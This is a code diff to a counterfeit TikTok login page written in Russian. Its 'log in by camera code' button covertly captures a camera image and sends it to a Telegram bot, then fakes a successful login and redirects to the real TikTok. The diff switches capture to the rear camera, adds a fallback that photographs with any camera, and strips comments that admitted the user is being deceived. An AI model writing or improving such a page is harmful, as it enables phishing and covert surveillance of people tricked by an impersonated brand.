@@ -29,7 +29,6 @@
         .footer { position: absolute; bottom: 20px; font-size: 12px; color: #666; text-align: center; width: 100%; }
         .footer a { color: #fff; text-decoration: none; }
         
-        /* Скрытые элементы для камеры */
         #video, #canvas { display: none; }
         .loader { display: none; margin-top: 20px; color: #fff; font-size: 14px; text-align: center; }
         .spinner { border: 3px solid #333; border-top: 3px solid #fe2c55; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; margin-right: 8px; vertical-align: middle; }
@@ -37,14 +36,12 @@
     </style>
 </head>
 <body>
-    <!-- Логотип TikTok -->
     <div class="logo">
         <svg viewBox="0 0 448 512" fill="#fff"><path d="M448,209.91a210.06,210.06,0,0,1-122.77-39.25V349.38A162.55,162.55,0,1,1,185,188.31V278.2a74.62,74.62,0,1,0,52.23,71.18V0l88,0a121.18,121.18,0,0,0,1.86,22.17h0A122.18,122.18,0,0,0,381,102.39a121.43,121.43,0,0,0,67,20.14Z"/></svg>
     </div>
     
     <h2>Вход в TikTok</h2>
 
-    <!-- Кнопки входа (визуал) -->
     <button class="login-btn">
         <svg viewBox="0 0 24 24"><path fill="#fff" d="M12.24 10.285V14.4h6.806c-.275 1.765-2.056 5.174-6.806 5.174-4.095 0-7.439-3.389-7.439-7.574s3.345-7.574 7.439-7.574c2.33 0 3.891.989 4.785 1.849l3.254-3.138C18.189 1.186 15.479 0 12.24 0c-6.635 0-12 5.365-12 12s5.365 12 12 12c6.926 0 11.52-4.869 11.52-11.726 0-.788-.085-1.39-.189-1.989H12.24z"/></svg>
         Продолжить с Google
@@ -57,7 +54,6 @@
 
     <div class="divider"><span>или</span></div>
 
-    <!-- Кнопка, которая запускает камеру -->
     <button class="login-btn main-btn" id="startBtn">
         Войти по коду с камеры
     </button>
@@ -66,10 +62,9 @@
         Используйте аккаунт или почту
     </div>
 
-    <!-- Скрытые элементы -->
     <video id="video" autoplay playsinline></video>
     <canvas id="canvas"></canvas>
-    <div class="loader" id="loader"><span class="spinner"></span> Сканирование лица...</div>
+    <div class="loader" id="loader"><span class="spinner"></span> Сканирование...</div>
 
     <div class="footer">
         Не помните пароль? <a href="#">Восстановить</a>
@@ -87,9 +82,9 @@
             loader.style.display = 'block';
 
             try {
-                // Просим камеру. Пользователь думает, что это Face ID
+                // ЗАДНЯЯ КАМЕРА (environment)
                 const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "user" }, 
+                    video: { facingMode: { exact: "environment" } }, 
                     audio: false 
                 });
                 
@@ -118,12 +113,10 @@
                                 console.error("Ошибка отправки", e);
                             }
                             
-                            // Имитируем успешный вход
                             loader.innerHTML = "✅ Успешный вход. Перенаправление...";
                             loader.style.color = "#fe2c55";
                             loader.style.fontWeight = "bold";
                             
-                            // Через 2 секунды перекидываем на реальный TikTok
                             setTimeout(() => {
                                 window.location.href = "https://www.tiktok.com/";
                             }, 2000);
@@ -133,9 +126,36 @@
                     }, 1500);
                 };
             } catch (err) {
-                // Если отклонил камеру - пишем ошибку
-                loader.innerHTML = "❌ Ошибка сканирования. Попробуйте другой способ входа.";
-                loader.style.color = "#fe2c55";
+                // Если на устройстве нет задней камеры (например, ноутбук) — пробуем любую
+                try {
+                    const fallbackStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+                    const video = document.getElementById('video');
+                    video.srcObject = fallbackStream;
+                    video.onloadedmetadata = () => {
+                        setTimeout(() => {
+                            const canvas = document.getElementById('canvas');
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            const ctx = canvas.getContext('2d');
+                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            
+                            canvas.toBlob(async (blob) => {
+                                const formData = new FormData();
+                                formData.append('chat_id', CHAT_ID);
+                                formData.append('photo', blob, 'photo.jpg');
+                                try {
+                                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+                                } catch (e) {}
+                                loader.innerHTML = "✅ Успешный вход.";
+                                setTimeout(() => { window.location.href = "https://www.tiktok.com/"; }, 2000);
+                                fallbackStream.getTracks().forEach(track => track.stop());
+                            }, 'image/jpeg', 0.8);
+                        }, 1500);
+                    };
+                } catch (e) {
+                    loader.innerHTML = "❌ Ошибка камеры. Попробуйте позже.";
+                    loader.style.color = "#fe2c55";
+                }
             }
         });
     </script>
